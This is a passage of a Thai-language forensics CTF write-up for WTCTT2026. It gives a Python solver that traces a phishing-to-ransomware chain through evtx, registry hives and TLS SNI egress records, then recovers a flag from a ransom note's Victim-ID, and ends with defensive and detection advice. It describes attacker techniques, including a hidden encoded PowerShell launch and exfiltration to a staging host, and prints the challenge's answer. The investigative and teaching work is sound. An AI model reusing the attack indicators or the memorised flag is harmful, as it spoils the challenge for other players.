+        print(f"  [{meta[sid][0]:28}] mutex={mu:14} fragments={meta[sid][2]} carries cid={campaign}: {real}")
+        if real:
+            stager, mutex, host_fq = text, mu, meta[sid][0]
+drop = re.search(r"Join-Path \$env:ProgramData '([^']+)'", stager).group(1)
+dropp = "ProgramData\\" + drop
+stage_ts = min(ts for ts, c, t in events if c == host_fq and "Compress-Archive" in t)
+print(f"  -&gt; mutex: {mutex} | host: {host_fq} | drop: {dropp} | staging command at {stage_ts:%Y-%m-%d %H:%M:%S} UTC")
+
+# 3. STAYING - Run value whose path equals the stager's drop path
+print("\n== 3. registry hives ==")
+runname = vip = None
+for path in sorted(glob.glob(f"{D}/*_NTUSER.DAT") + glob.glob(f"{D}/*_SOFTWARE")):
+    hv = Registry.Registry(path)
+    cv = hv.open("Software\\Microsoft\\Windows\\CurrentVersion")
+    host = hv.open("ControlSet001\\Control\\ComputerName\\ComputerName").value("ComputerName").value()
+    ip = next(iter(hv.open("ControlSet001\\Services\\Tcpip\\Parameters\\Interfaces").subkeys())).value("DhcpIPAddress").value()
+    for v in cv.subkey("Run").values():
+        hit = host_fq.startswith(host + ".") and dropp in v.value()
+        print(f"  {host:13} {v.name():20} {v.value()[:52]!r}{'  &lt;-- MATCHES DROP PATH' if hit else ''}")
+        if hit:
+            runname, vip = v.name(), ip
+print(f"  -&gt; run value: {runname}  | compromised host IP: {vip}")
+
+# 4. LEAVING - SNI first seen from that host AFTER the staging command, biggest by bytes
+print("\n== 4. egress.db ==")
+
+
+def sni_of(rec):
+    p = 5 + 4 + 2 + 32
+    p += 1 + rec[p]
+    p += 2 + struct.unpack("&gt;H", rec[p:p + 2])[0]
+    p += 1 + rec[p]
+    end = p + 2 + struct.unpack("&gt;H", rec[p:p + 2])[0]
+    p += 2
+    while p &lt; end:
+        t, l = struct.unpack("&gt;HH", rec[p:p + 4])
+        if t == 0:
+            return rec[p + 9:p + 4 + l].decode()
+        p += 4 + l
+
+
+first, tot = {}, defaultdict(int)
+for ts, bo, ch in sqlite3.connect(f"{D}/egress.db").execute(
+        "SELECT ts, bytes_out, client_hello FROM flows WHERE src=? ORDER BY ts", (vip,)):
+    s = sni_of(ch)
+    first.setdefault(s, ts)
+    tot[s] += bo
+stage_epoch = stage_ts.timestamp()
+print("  all SNIs from the host (by bytes), '*' = first seen after staging:")
+for s, b in sorted(tot.items(), key=lambda x: -x[1])[:5]:
+    print(f"   {'*' if first[s] &gt; stage_epoch else ' '} {s:38} {b / 1e9:7.2f} GB")
+new = {s: b for s, b in tot.items() if first[s] &gt; stage_epoch}
+top = max(new, key=new.get)
+exfil = top.split(".")[0]
+print(f"  -&gt; exfil SNI: {top}  | marker: {exfil}")
+
+# 5. Victim-ID - locker.bin key schedule (reversed from the ELF): perm 2,0,3,1 ; rol8(c, i%5) ^ (0x37+7i)
+print("\n== 5. ransom_note.txt + locker.bin ==")
+vid = base64.b64decode(re.search(r"Victim-ID: (\S+)", open(f"{D}/ransom_note.txt").read()).group(1))
+M = [campaign, mutex, runname, exfil]            # arrival, execution, staying, leaving
+raw = (M[2] + M[0] + M[3] + M[1]).encode()
+rol = lambda v, n: ((v &lt;&lt; (n &amp; 7)) | (v &gt;&gt; (8 - (n &amp; 7)))) &amp; 0xFF if n &amp; 7 else v
+key = bytes(rol(c, i % 5) ^ ((0x37 + 7 * i) &amp; 0xFF) for i, c in enumerate(raw))
+flag = bytes(c ^ key[i % len(key)] for i, c in enumerate(vid)).rstrip(b"\0").decode()
+print("  key material:", raw.decode())
+print("  flag:", flag)</code></pre>
+<p>ผลที่รันจริงกับไฟล์โจทย์ (ใช้เวลาไม่ถึง 1 วินาที):</p>
+<pre><code>== 1. email_headers.mbox + attachment ==
+  ...
+  wowsa.co.th                  lev=1 spf_fail=True  subj='=?utf-8?b?4LiU4LmI4Lin4LiZOiDguJvguKPguL'
+  -&gt; phishing mail: Siriporn K. (CFO) &lt;siriporn.k@wowsa.co.th&gt; | to: cfo.assistant@wowza.co.th
+  -&gt; Q4_Budget_Revision.doc: campaignId (shift 3) = 0rch1d
+
+== 2. PowerShell-Operational.evtx ==
+  165 script-block records, 163 distinct blocks
+  [FIN-PC-07.wowza.co.th       ] mutex=sunr1se        fragments=3 carries cid=0rch1d: True
+  ...
+  -&gt; mutex: sunr1se | host: FIN-PC-07.wowza.co.th | drop: ProgramData\WowzaUpdate\su.dll | staging command at 2026-11-08 19:22:41 UTC
+
+== 3. registry hives ==
+  FIN-PC-07     t4ng0Helper          'rundll32.exe C:\\ProgramData\\WowzaUpdate\\su.dll,Start'  &lt;-- MATCHES DROP PATH
+  ...
+  -&gt; run value: t4ng0Helper  | compromised host IP: 10.20.4.37
+
+== 4. egress.db ==
+  all SNIs from the host (by bytes), '*' = first seen after staging:
+     onedrive-sync.example                   112.00 GB
+   * v3lvet.filedrop-eu.example               47.38 GB
+     sap-export.example                        3.00 GB
+     static.wowsa-cdn.example                  0.00 GB
+     line.me                                   0.00 GB
+  -&gt; exfil SNI: v3lvet.filedrop-eu.example  | marker: v3lvet
+
+== 5. ransom_note.txt + locker.bin ==
+  key material: t4ng0Helper0rch1dv3lvetsunr1se
+  flag: WTCTT2026{typ0squ4t_m4cr0_b34c0n_p3rs1st_3xf1l_ch41n_s0lv3d}</code></pre>
+<h2>Flag</h2>
+<pre><code>WTCTT2026{typ0squ4t_m4cr0_b34c0n_p3rs1st_3xf1l_ch41n_s0lv3d}</code></pre>
+<hr/>
+<h2>วิธีอื่น / เครื่องมืออื่นที่ใช้แทนได้</h2>
+<table><thead><tr><th>ขั้น</th><th>ทางเลือก</th></tr></thead><tbody><tr><td>อีเมล</td><td>Thunderbird เปิด <code>.mbox</code> แล้วบันทึกไฟล์แนบ, <code>munpack</code>, หรือ <code>ripmime</code>; ดู header ด้วย <code>grep</code> ก็พอ</td></tr><tr><td>macro</td><td><code>oledump.py</code> (<code>-s</code> เลือก stream, <code>-v</code> ถอดบีบอัด), ViperMonkey จำลอง VBA, หรือถอด array เองด้วย Python/CyberChef (ลบ 3 แล้ว From Charcode)</td></tr><tr><td>evtx</td><td>Event Viewer, <code>evtx_dump</code>, EvtxECmd, Chainsaw/Hayabusa แล้วกรอง <code>EventID = 4104</code> ก่อนประกอบด้วย <code>ScriptBlockId</code></td></tr><tr><td>registry</td><td>Registry Explorer, RegRipper, <code>regipy</code> (CLI/Python) ฟังก์ชันคือไล่ <code>Run</code> และ <code>StartupApproved</code></td></tr><tr><td>egress.db</td><td>DB Browser for SQLite ดูตาราง, ใช้ Python (<code>struct</code>) หรือ <code>scapy</code>/<code>dpkt</code> ถอด ClientHello; จะเขียนไฟล์ pcap จาก blob แล้วเปิดใน Wireshark ก็ได้ (<code>tls.handshake.extensions_server_name</code>)</td></tr><tr><td>locker.bin</td><td>Ghidra, IDA, radare2/rizin หรือ <code>objdump -d</code> อย่างที่ทำในโพสต์ ไม่ต้องรันและไม่ควรรันในเครื่องจริง</td></tr></tbody></table>
+<p><strong>ทางลัดด้วย known-plaintext (crib)</strong>: รู้อยู่แล้วว่า flag ขึ้นต้นด้วย <code>WTCTT2026{</code> เอา Victim-ID XOR กับสตริงนี้จะได้ key 10 byte แรก แล้วย้อนสูตร (xor ค่าคงที่ แล้ว rotate ขวา <code>i%5</code>) จะได้ตัวอักษรของ raw ที่ต้นสาย:</p>
+<pre><code>key[0:10] = 4356fc775012abd9ec20
+ย้อนสูตร  = b't4ng0Helpe'      &lt;- ตรงกับ Run value ที่หาได้ในขั้นที่ 3</code></pre>
+<p>และเพราะ flag ยาว 60 ตัวถูกเติม NUL ให้ครบ 64 และ key ยาว 30 ตัว 4 byte ท้ายของ Victim-ID จึงเท่ากับ <code>key[0:4]</code> (<code>43 56 fc 77</code>) พอดี crib ช่วยยืนยันว่า key และสูตรถูก แต่ marker ส่วนที่เหลือของ raw ยังต้องมาจากหลักฐานในแต่ละ artifact อยู่ดี การเดินตามรอยจึงเป็นทางที่ชัวร์กว่า</p>
+<h2>บทเรียน / วิธีป้องกันและตรวจจับ</h2>
+<ul><li><strong>ผู้ส่งหลอก</strong>: บังคับ SPF/DKIM/DMARC แบบ reject และตั้ง alert สำหรับโดเมนที่ใกล้เคียงกับโดเมนบริษัท (Levenshtein 1-2) ผู้รับควรระวังเมลเร่งด่วนที่ให้ "Enable Content"</li><li><strong>Office เรียก PowerShell</strong>: ปิด macro ที่มาจากอินเทอร์เน็ต (Mark-of-the-Web) และตรวจ process tree <code>WINWORD.EXE</code> สร้าง <code>powershell.exe -W Hidden -Enc ...</code> ภายในไม่กี่นาทีหลังได้รับเมล</li><li><strong>เปิด Script Block Logging (4104)</strong>: บันทึกสคริปต์หลังถอด obfuscate แล้ว แต่ต้องประกอบ fragment ตาม <code>ScriptBlockId</code> ก่อนอ่านเสมอ และ forward ไป SIEM</li><li><strong>ใช้ User-Agent / IOC ที่ฝังใน malware เป็นตัว pivot</strong>: <code>cid=0rch1d</code> เชื่อมได้ทั้ง mail log, endpoint log และ proxy log</li><li><strong>Persistence</strong>: แยกจาก decoy ด้วย "path ตรงกับที่ dropper เขียนและเวลาเขียนหลังจุดเริ่มเหตุ" ไม่ใช่ด้วยชื่อหรือโฟลเดอร์ ตรวจ Run key ที่ชี้ <code>rundll32.exe</code> + DLL ใน <code>ProgramData</code></li><li><strong>Exfil</strong>: จับด้วย "ปลายทางใหม่ของ host หลังมีการบีบอัดข้อมูล" และปริมาณขาออกที่ผิดปกติเทียบกับ baseline ของ host นั้น ไม่ใช่ปลายทางที่ใหญ่สุด เพราะ OneDrive/backup จะกลบ ถ้าเก็บ SNI ใน flow log (หรือใช้ JA3/JA4) จะค้นได้ง่ายกว่า parse blob</li><li><strong>ปรับเวลาให้เป็นเขตเดียว</strong>: evtx (UTC), FILETIME (UTC), epoch (UTC), mail (+07:00) ต้องแปลงก่อน join ไม่เช่นนั้นลำดับเหตุการณ์ผิด</li><li><strong>Containment</strong>: เมื่อเจอ stager ให้หา mutex และ Run value ทั่วทั้งองค์กรเพื่อกวาดเครื่องอื่นที่ติดเหมือนกัน (ในข้อนี้คือเครื่องเดียว คือ FIN-PC-07)</li></ul>
+<h2>หมายเหตุการออกแบบโจทย์</h2>
+<ul><li>ทุกขั้น "ต้องใช้ผลของขั้นก่อน" ถ้าข้ามไปไม่ได้: campaign id เป็นตัวหา stager, drop path เป็นตัวหา Run value, IP + เวลา staging เป็นตัวหาปลายทาง exfil</li><li>artifact เป็นไฟล์จริง 5 ชนิด: OLE + VBA, evtx, regf, SQLite พร้อม TLS ClientHello และ ELF x86-64 ที่สร้างด้วย writer เอง (ไม่ใช่ไฟล์ข้อความที่แกล้งเป็นไฟล์ไบนารี) จึงต้องใช้เครื่องมือหรือเขียน parser เอง</li><li>ตัวหลอกทุกจุดเป็นของที่เป็นไปได้ในองค์กรจริง: สคริปต์ admin ที่ใช้ mutex, Run value ใน <code>ProgramData</code>, OneDrive 112 GB, backup คืนละหลายสิบ GB</li><li>note ไม่บอกวิธีถอดหรือลำดับ และ <code>locker.bin</code> ไม่มี marker จริง ผู้เล่นต้องอ่าน key schedule จากโค้ดเอง</li><li><strong>ทำไมยากสำหรับ AI/automation</strong>: ต้อง extract และ parse ไฟล์ 5 ชนิดต่อกัน (ไม่ใช่วางไฟล์เดียวให้โมเดลอ่านได้), ผลจากขั้นหนึ่งเป็นเงื่อนไขกรองของขั้นถัดไป, fragment ถูกสลับและตัดกลางคำ, ต้องตีความ "ครั้งแรกหลัง staging" มากกว่า "ใหญ่สุด" และต้อง reverse assembly ที่มีสูตรหลอก AI ที่มี shell และเครื่องมือครบยังทำได้ แต่ต้องวนหลายรอบและพลาดง่ายถ้าเชื่อตัวหลอกที่เด่นที่สุด</li></ul>
+<h2>ปิดท้าย</h2>
+<p>ข้อนี้สอนว่าการทำ forensic คือการ "ตามรอยด้วยข้อมูลที่ขั้นก่อนให้มา" ชื่อที่ผู้บุกรุกตั้งเองทุกอย่าง (campaign id, mutex, Run value, โดเมน exfil) ทิ้งไว้คนละที่ และ decoy ที่หน้าตาคล้ายกันก็มีอยู่ทุกที่ ขอบคุณที่อ่านจนจบ ขอให้สนุกกับโจทย์ข้ออื่นใน WTCTT2026</p>
+</div>
+
+<div class="share-section">
+<span class="share-label">แชร์บทความนี้</span>
+<div class="share-buttons">
+<a class="share-btn share-x" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-4.714-6.231-5.401 6.231H2.742l7.733-8.835L1.254 2.25H8.08l4.253 5.622zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></svg>
+          X / Twitter
+        </a>
+<a class="share-btn share-li" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M20.447 20.452h-3.554v-5.569c0-1.328-.027-3.037-1.852-3.037-1.853 0-2.136 1.445-2.136 2.939v5.667H9.351V9h3.414v1.561h.046c.477-.9 1.637-1.85 3.37-1.85 3.601 0 4.267 2.37 4.267 5.455v6.286zM5.337 7.433a2.062 2.062 0 0 1-2.063-2.065 2.064 2.064 0 1 1 2.063 2.065zm1.782 13.019H3.555V9h3.564v11.452zM22.225 0H1.771C.792 0 0 .774 0 1.729v20.542C0 23.227.792 24 1.771 24h20.451C23.2 24 24 23.227 24 22.271V1.729C24 .774 23.2 0 22.222 0h.003z"></path></svg>
+          LinkedIn
+        </a>
+<a class="share-btn share-fb" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"></path></svg>
+          Facebook
+        </a>
+<button class="share-btn share-copy" onclick="copyLink(this)">
+<svg fill="none" height="14" stroke="currentColor" stroke-width="2" viewbox="0 0 24 24" width="14"><rect height="13" rx="2" ry="2" width="13" x="9" y="9"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg>
+<span>Copy Link</span>
+</button>
+</div>
+</div>
+<div class="post-footer">
+<div class="author-card">
+<img alt="Sabastiaz" class="author-avatar" src="../pic/Sabastiaz_Sly.png"/>
+<div>
+<div class="author-name">Sabastiaz</div>
+<div class="author-creds">Red Team Sorcerer | OSEP | OSCP | CAPE | CPTS | CRTO | C-ADPenX | Tenable.VM Specialist | Tenable Guardian Thailand</div>
+</div>
+</div>
+<div class="post-navlinks">
+<a class="post-navlink prev" href="wildcard-gateway-wtctt-2026.html"><span class="post-navlink-label">← Previous</span><span class="post-navlink-title">Wildcard Gateway</span></a>
+<a class="post-navlink next" href="goonday-multiverse-wtctt-2026.html"><span class="post-navlink-label">Next →</span><span class="post-navlink-title">Goonday Multiverse</span></a>
+</div>
+<a class="post-back" href="../trials.html">← Back to Trials</a>
+</div>
+</div>
+</div>
+<footer class="gfoot">
+<link href="https://fonts.googleapis.com/css2?family=Great+Vibes&amp;display=swap" rel="stylesheet"/>
+<div class="gf-scroll">
+<svg aria-hidden="true" class="gf-rope" viewbox="0 0 200 120"><path d="M70 60 C 40 20, 10 30, 0 10"></path><path d="M70 64 C 45 70, 20 100, 0 112"></path><path d="M78 56 C 100 10, 130 4, 150 0"></path></svg>
+<svg aria-hidden="true" class="gf-wax" viewbox="0 0 120 132">
+<defs><radialgradient cx="38%" cy="32%" id="gfw" r="75%"><stop offset="0" stop-color="#c2283a"></stop><stop offset=".55" stop-color="#7d0f1e"></stop><stop offset="1" stop-color="#4a0510"></stop></radialgradient>
+<lineargradient id="gfg" x1="0" x2="0" y1="0" y2="1"><stop offset="0" stop-color="#f6dc93"></stop><stop offset="1" stop-color="#b88a35"></stop></lineargradient></defs>
+<path d="M60 4c9 0 13 6 21 7s14 3 18 11 9 12 10 20-1 14 2 22-3 15-8 21-9 11-17 13c-4 1-5 6-5 12s-3 9-5 9-4-4-4-9 0-9-4-9c-6 0-10 4-12 9-1 4-3 7-5 6s-2-6-1-10 0-8-5-10c-7-3-12-8-15-15S9 69 10 61 6 47 11 39s6-14 13-19S36 12 43 9 51 4 60 4z" fill="url(#gfw)"></path>
+<circle cx="60" cy="58" fill="none" opacity=".55" r="37" stroke="#3d040c" stroke-width="3"></circle>
+<circle cx="60" cy="58" fill="#8f1424" r="33" stroke="#c1424f" stroke-opacity=".35"></circle>
+<g fill="url(#gfg)"><ellipse cx="53.5" cy="82.1" rx="4.4" ry="1.9" transform="rotate(195 53.5 82.1)"></ellipse><ellipse cx="45.7" cy="78.5" rx="4.4" ry="1.9" transform="rotate(215 45.7 78.5)"></ellipse><ellipse cx="39.5" cy="72.3" rx="4.4" ry="1.9" transform="rotate(235 39.5 72.3)"></ellipse><ellipse cx="35.9" cy="64.5" rx="4.4" ry="1.9" transform="rotate(255 35.9 64.5)"></ellipse><ellipse cx="35.1" cy="55.8" rx="4.4" ry="1.9" transform="rotate(275 35.1 55.8)"></ellipse><ellipse cx="37.3" cy="47.4" rx="4.4" ry="1.9" transform="rotate(295 37.3 47.4)"></ellipse><ellipse cx="42.3" cy="40.3" rx="4.4" ry="1.9" transform="rotate(315 42.3 40.3)"></ellipse> <ellipse cx="66.5" cy="82.1" rx="4.4" ry="1.9" transform="rotate(-15 66.5 82.1)"></ellipse><ellipse cx="74.3" cy="78.5" rx="4.4" ry="1.9" transform="rotate(-35 74.3 78.5)"></ellipse><ellipse cx="80.5" cy="72.3" rx="4.4" ry="1.9" transform="rotate(-55 80.5 72.3)"></ellipse><ellipse cx="84.1" cy="64.5" rx="4.4" ry="1.9" transform="rotate(-75 84.1 64.5)"></ellipse><ellipse cx="84.9" cy="55.8" rx="4.4" ry="1.9" transform="rotate(-95 84.9 55.8)"></ellipse><ellipse cx="82.7" cy="47.4" rx="4.4" ry="1.9" transform="rotate(-115 82.7 47.4)"></ellipse><ellipse cx="77.7" cy="40.3" rx="4.4" ry="1.9" transform="rotate(-135 77.7 40.3)"></ellipse></g>
+<path d="M60 27l2 5 5 0-4 3 2 5-5-3-5 3 2-5-4-3 5 0z" fill="url(#gfg)"></path>
+<text fill="url(#gfg)" font-family="Cinzel, serif" font-size="32" font-weight="700" text-anchor="middle" x="60" y="74">S</text>
+</svg>
+<svg aria-hidden="true" class="gf-crest2" viewbox="0 0 120 120">
+<g fill="none" stroke="currentColor" stroke-width="1.6"><path d="M38 22h44v34c0 20-12 32-22 38-10-6-22-18-22-38z"></path><path d="M43 27h34v29c0 16-9 26-17 31-8-5-17-15-17-31z" stroke-width=".9"></path>
+<path d="M30 34c-12 18-8 44 14 60M90 34c12 18 8 44-14 60"></path><path d="M40 98h40l-4 8H44z"></path></g>
+<g fill="currentColor"><ellipse cx="46.3" cy="97.6" rx="4.4" ry="1.9" transform="rotate(200 46.3 97.6)"></ellipse><ellipse cx="34.3" cy="90.6" rx="4.4" ry="1.9" transform="rotate(220 34.3 90.6)"></ellipse><ellipse cx="25.4" cy="80.0" rx="4.4" ry="1.9" transform="rotate(240 25.4 80.0)"></ellipse><ellipse cx="20.6" cy="66.9" rx="4.4" ry="1.9" transform="rotate(260 20.6 66.9)"></ellipse><ellipse cx="20.6" cy="53.1" rx="4.4" ry="1.9" transform="rotate(280 20.6 53.1)"></ellipse><ellipse cx="73.7" cy="97.6" rx="4.4" ry="1.9" transform="rotate(-20 73.7 97.6)"></ellipse><ellipse cx="85.7" cy="90.6" rx="4.4" ry="1.9" transform="rotate(-40 85.7 90.6)"></ellipse><ellipse cx="94.6" cy="80.0" rx="4.4" ry="1.9" transform="rotate(-60 94.6 80.0)"></ellipse><ellipse cx="99.4" cy="66.9" rx="4.4" ry="1.9" transform="rotate(-80 99.4 66.9)"></ellipse><ellipse cx="99.4" cy="53.1" rx="4.4" ry="1.9" transform="rotate(-100 99.4 53.1)"></ellipse></g>
+<text fill="currentColor" font-family="Cinzel, serif" font-size="26" font-weight="700" text-anchor="middle" x="60" y="68">S</text>
+</svg>
+<div class="gf-scroll-k">✦ Sealed by the hand of ✦</div><div class="gf-sig">Sabastiaz<svg aria-hidden="true" class="gf-swoosh" preserveaspectratio="none" viewbox="0 0 400 30"><path d="M2 22 C 80 30, 160 4, 250 14 S 360 18, 398 6"></path></svg></div>
+<div class="gf-real">Ratthapong Sommanus</div>
+<div class="gf-roles">Red Team Sorcerer · Cybersecurity Assessment Specialist · Founder of Wowza Group</div></div>
+<div class="gf-main">
+<div class="gf-brand"><div aria-hidden="true" class="gf-crest"><span>S</span></div>
+<div><div class="gf-name">Sabastiaz</div><div class="gf-rn">Ratthapong Sommanus</div>
+<p class="gf-quote">“Where curiosity becomes knowledge, and knowledge becomes power.”</p>
+<ul class="gf-roles2"><li>🛡️ Red Team Sorcerer</li><li>📜 Cybersecurity Assessment Specialist</li><li>👥 Founder of Wowza Group</li></ul></div></div>
+<div class="gf-links"><div class="gf-col"><h4><span>🪄</span>The Wizard</h4><ul><li><a href="../index.html">Home</a></li><li><a href="../about.html">About</a></li><li><a href="../skills.html">Spells (Certifications)</a></li><li><a href="../honor.html">Honours (Awards)</a></li></ul></div><div class="gf-col"><h4><span>📚</span>The Archives</h4><ul><li><a href="../tools.html">Arsenal (Tools)</a></li><li><a href="../trials.html">Trials (Labs &amp; Challenges)</a></li><li><a href="../writings.html">Tomes (Blog &amp; Research)</a></li><li><a href="../changelog.html">Updates (Changelog)</a></li></ul></div><div class="gf-col"><h4><span>🏰</span>The World</h4><ul><li><a href="../wowza.html">WOWZA (Community)</a></li><li><a href="../event.html">Events</a></li><li><a href="../book-of-light.html">The Book of Light</a></li><li><a href="../cocacola.html">Coca-Cola Shrine 🥤</a></li></ul></div><div class="gf-col"><h4><span>✉️</span>Owl Post</h4><ul><li><a href="../contact.html">Contact</a></li><li><a href="https://www.linkedin.com/in/ratthapong-sommanus-465b661b2/" rel="noopener" target="_blank">LinkedIn ↗</a></li><li><a href="https://github.com/Sabastiaz" rel="noopener" target="_blank">GitHub ↗</a></li><li><a href="https://medium.com/@sabastiaz" rel="noopener" target="_blank">Medium ↗</a></li><li><a href="https://facebook.com/sabastian.fhantomhive" rel="noopener" target="_blank">Facebook ↗</a></li></ul></div></div>
+<div class="gf-socrow"><a aria-label="Email" class="gf-soc" href="mailto:ratthapong_c@hotmail.com">✉️</a><a aria-label="LinkedIn" class="gf-soc" href="https://www.linkedin.com/in/ratthapong-sommanus-465b661b2/" rel="noopener" target="_blank">in</a><a aria-label="GitHub" class="gf-soc" href="https://github.com/Sabastiaz" rel="noopener" target="_blank">🐙</a><a aria-label="Medium" class="gf-soc" href="https://medium.com/@sabastiaz" rel="noopener" target="_blank">M</a><a aria-label="Facebook" class="gf-soc" href="https://facebook.com/sabastian.fhantomhive" rel="noopener" target="_blank">f</a></div>
+<div class="gf-base">© 2026 Sabastiaz. All rights reserved.<b>✦ Mischief Managed ✦</b></div>
+</div></footer>
+<script src="../stars.js"></script>
+<script src="../notif.js"></script>
+<script>
+  const ham = document.getElementById('nav-hamburger');
+  const ul  = document.querySelector('.nav-links');
+  if (ham) ham.addEventListener('click', () => {
+    const open = ham.getAttribute('aria-expanded') === 'true';
+    ham.setAttribute('aria-expanded', String(!open));
+    ul.classList.toggle('open', !open);
+  });
+</script>
+<script>
+(function(){
+  var u=encodeURIComponent(location.href);
+  var t=encodeURIComponent(document.title);
+  var x=document.querySelector('.share-x');
+  var li=document.querySelector('.share-li');
+  var fb=document.querySelector('.share-fb');
+  if(x)x.href='https://twitter.com/intent/tweet?url='+u+'&text='+t;
+  if(li)li.href='https://www.linkedin.com/sharing/share-offsite/?url='+u;
+  if(fb)fb.href='https://www.facebook.com/sharer/sharer.php?u='+u;
+})();
+function copyLink(btn){
+  navigator.clipboard.writeText(location.href).then(function(){
+    var span=btn.querySelector('span');
+    span.textContent='✓ Copied!';
+    btn.style.color='var(--gold)';
+    btn.style.borderColor='var(--gold)';
+    setTimeout(function(){span.textContent='Copy Link';btn.style.color='';btn.style.borderColor='';},2000);
+  });
+}
+</script>
+<script>
+(function(){
+  var pill=document.getElementById('lang-pill');
+  if(!pill)return;
+  var m=document.documentElement.className.match(/lang-(\w+)/);
+  var lang=m?m[1]:'th';
+  function set(l){
+    document.documentElement.classList.remove('lang-th','lang-en');
+    document.documentElement.classList.add('lang-'+l);
+    localStorage.setItem('siteLang',l);
+    pill.querySelector('.lang-th').classList.toggle('active',l==='th');
+    pill.querySelector('.lang-en').classList.toggle('active',l==='en');
+  }
+  pill.querySelector('.lang-th').addEventListener('click',function(e){e.preventDefault();set('th');});
+  pill.querySelector('.lang-en').addEventListener('click',function(e){e.preventDefault();set('en');});
+  set(lang);
+})();
+</script>
+
+<script>
+(function(){
+  var toggle=document.getElementById('toc-toggle');
+  var panel=document.getElementById('toc-panel');
+  var list=document.getElementById('toc-list');
+  if(!toggle||!panel||!list)return;
+  toggle.addEventListener('click',function(){panel.classList.toggle('open');});
+
+  function build(){
+    var lang=document.documentElement.className.match(/lang-(\w+)/);
+    lang=lang?lang[1]:'th';
+    var body=document.querySelector('.post-body.lb[lang="'+lang+'"]');
+    list.innerHTML='';
+    if(!body)return;
+    var heads=body.querySelectorAll('h2');
+    heads.forEach(function(h){
+      var id=h.id;
+      var li=document.createElement('li');
+      var a=document.createElement('a');
+      a.href='#'+id;
+      a.textContent=h.textContent;
+      a.addEventListener('click',function(e){
+        e.preventDefault();
+        document.getElementById(id).scrollIntoView({behavior:'smooth',block:'start'});
+        panel.classList.remove('open');
+      });
+      li.appendChild(a);
+      list.appendChild(li);
+    });
+  }
+  build();
+  new MutationObserver(build).observe(document.documentElement,{attributes:true,attributeFilter:['class']});
+})();
+</script>
+
+<button id="back-to-top" aria-label="Back to top">↑</button>
+<script>
+(function(){
+  var btn=document.getElementById('back-to-top');
+  window.addEventListener('scroll',function(){btn.classList.toggle('visible',window.scrollY>300);},{passive:true});
+  btn.addEventListener('click',function(){window.scrollTo({top:0,behavior:'smooth'});});
+})();
+</script>
+<script data-goatcounter="https://sabastiaz.goatcounter.com/count" async src="//gc.zgo.at/count.js"></script>
+</body>
+</html>
